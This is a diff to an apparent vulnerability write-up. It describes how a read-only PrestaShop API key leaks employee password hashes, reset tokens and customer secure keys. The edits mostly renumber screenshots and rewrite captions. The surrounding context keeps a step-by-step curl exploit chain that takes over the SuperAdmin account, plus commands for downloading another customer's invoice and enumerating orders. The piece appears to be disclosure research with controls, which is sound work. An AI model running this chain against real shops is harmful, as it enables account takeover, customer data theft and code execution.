@@ -170,6 +170,8 @@ HTTP/1.1 401 Unauthorized
 <error><code>26</code><message>Resource of type 'employees' is not allowed with this key</message></error>
 ```
 
+![negative control](/assets/img/prestashop_ro_api_key/01-negative-control.png)
+
 Good. A key without the `employees` grant can't touch it.
 
 **Step 1. Read the staff table.**
@@ -194,14 +196,11 @@ Expected, trimmed to the fields that matter:
 
 Three things are already done, right here, from one `GET`. The bcrypt hash is disclosed. The target picks itself, because `id_profile=1` is SuperAdmin, so I never had to guess who to go after. And the token field is present and empty, because no reset is pending yet.
 
-![employees API response](/assets/img/prestashop_ro_api_key/02-employees-api.png)
-*The `(employees, GET)` key returning `passwd` and `reset_password_token` in the clear. One grant, full staff table.*
+![employees API response](/assets/img/prestashop_ro_api_key/02-employees-dump.png)
+*The full employee record from a single `GET`: bcrypt `passwd` hash disclosed, `id_profile=1` (SuperAdmin), and `reset_password_token` present but empty.*
 
-![negative control](/assets/img/prestashop_ro_api_key/03-negative-control.png)
-*The same URL with the countries-only key: HTTP 401. This is the control that makes the finding a finding.*
-
-![reset_password_token empty before any reset](/assets/img/prestashop_ro_api_key/04-token-empty.png)
-*Baseline: `GET /api/employees/1` through the read-only key, the token field present and empty — no reset pending yet.*
+![baseline: reset token field empty](/assets/img/prestashop_ro_api_key/03-token-empty.png)
+*Baseline for the before/after: `GET /api/employees/1` filtered to `reset_password_token` — empty, because no reset is pending yet.*
 
 **Step 2. Trigger the reset yourself.** No API key here, no session, just the public form. It needs a CSRF token, so fetch the login page first and reuse its token and cookie jar.
 
@@ -236,8 +235,7 @@ Expected:
 
 And there it is. This is the whole flaw in a single response. A `GET` only key just read a credential that authorises a password write on another principal. The field that was empty in step 1 now holds a live token I can use.
 
-![live reset token read through a read-only key](/assets/img/prestashop_ro_api_key/04-token-read.png)
-*The same field that was empty in step 1 now holds the live 40 character token, read straight back through the read-only key.*
+![live reset token read through a read-only key](/assets/img/prestashop_ro_api_key/05-token-read.png)
 
 **Step 4. The reset form answers an anonymous requester.**
 
@@ -248,18 +246,19 @@ curl -s -o /dev/null -w '%{http_code} %{size_download}\n' \
 
 Expected: `200 13863`. That's a password form, served with no session at all.
 
-![reset-password URL built from the leaked token](/assets/img/prestashop_ro_api_key/05-reset-url.png)
-*The reset-password URL assembled from the token read through the API key.*
-
-![reset form served anonymously](/assets/img/prestashop_ro_api_key/05-reset-form.png)
-*The reset password form in a private window, token in the address bar, no login wall in front of it.*
+![reset form served anonymously](/assets/img/prestashop_ro_api_key/06-reset-form.png)
+*The reset-password form rendered straight from the leaked token in a fresh browser — no login, no session.*
 
 **Step 5. Set a password, then sign in.** Same CSRF dance as before, this time pulling the token from the reset page.
 
 ```bash
 curl -c jar2 -s "$SHOP/$ADMIN/reset-password/$TOKEN" -o reset.html
 RT=$(grep -o 'name="reset_password\[_token\]" value="[^"]*"' reset.html | cut -d'"' -f4)
+```
 
+![reset-password URL built from the leaked token](/assets/img/prestashop_ro_api_key/07-reset-url.png)
+
+```bash
 curl -b jar2 -c jar2 -s -o /dev/null -w '%{http_code}\n' \
   -X POST "$SHOP/$ADMIN/reset-password/$TOKEN" \
   -d "reset_password[new_password][first]=PwnedByAudit#2026" \
@@ -274,12 +273,18 @@ curl -b jar2 -c jar2 -s -L -o bo.html -w '%{http_code} %{size_download}\n' \
 grep -c -E 'Dashboard|Catalog|Customers|Modules|Advanced Parameters' bo.html
 ```
 
+
+
+
+
+
+
 Expected: `200` on the reset, then `200 158471` on the login, then `5` menu entries matched. That session is SuperAdmin.
 
-![password changed successfully](/assets/img/prestashop_ro_api_key/06-reset-success.png)
+![password changed successfully](/assets/img/prestashop_ro_api_key/08-reset-success.png)
 *The reset form confirms the password was changed, still with no authentication involved.*
 
-![back office dashboard](/assets/img/prestashop_ro_api_key/06-dashboard.png)
+![back office dashboard](/assets/img/prestashop_ro_api_key/09-dashboard.png)
 *The back office dashboard, logged in with the attacker-chosen password. Full left menu, including Modules and Advanced Parameters.*
 
 From a SuperAdmin session, installing a module is a supported path to code execution on the host, so this doesn't stop at the admin panel. And the legitimate owner is now locked out of the account whose password just got rewritten.
@@ -385,7 +390,7 @@ customers returned: 10
 PASS  secure_key disclosed for EVERY customer (10/10)
 ```
 
-![customers API response](/assets/img/prestashop_ro_api_key/07-customers-api.png)
+![customers API response](/assets/img/prestashop_ro_api_key/10-customers-dump.png)
 *One request, every customer, each with their `secure_key` and `passwd`.*
 
 **Step 2. Download another customer's invoice with no session.**
@@ -407,7 +412,7 @@ Expected:
 
 That PDF carries the victim's full billing and delivery address and their purchase history. No session was involved in getting it.
 
-![cross-customer invoice](/assets/img/prestashop_ro_api_key/08-invoice.png)
+![cross-customer invoice](/assets/img/prestashop_ro_api_key/11-invoice.png)
 *Another customer's invoice PDF, address block visible, pulled with no cookie sent.*
 
 **Step 3. The controls that make it a vulnerability.** Same discipline as flaw 1, prove it's the key doing the work.
@@ -428,7 +433,7 @@ The invoice was not found.
 
 A wrong key is correctly refused, and a missing key hits the login gate. So the API-read key is precisely the thing that bypasses authentication, nothing else.
 
-![invoice controls](/assets/img/prestashop_ro_api_key/09-invoice-controls.png)
+![invoice controls](/assets/img/prestashop_ro_api_key/12-invoice-controls.png)
 *Both controls in one capture: a wrong key refused, a missing key redirected to login. This is what separates it from CVE-2024-34717.*
 
 **Step 4. Enumeration oracle.** Replay one key across order ids.
@@ -443,7 +448,7 @@ done
 
 Expected: `application/pdf` for order 8, `text/html` for 1 to 7. That differential tells you exactly which orders belong to the key holder, which is a neat little oracle on top of everything else.
 
-![enumeration oracle across order ids](/assets/img/prestashop_ro_api_key/09-oracle.png)
+![enumeration oracle across order ids](/assets/img/prestashop_ro_api_key/13-oracle.png)
 *Replaying one key across order ids: `application/pdf` only for the order the key owns, `text/html` for the rest.*
 
 **Step 5. Write a password onto a guest account.**
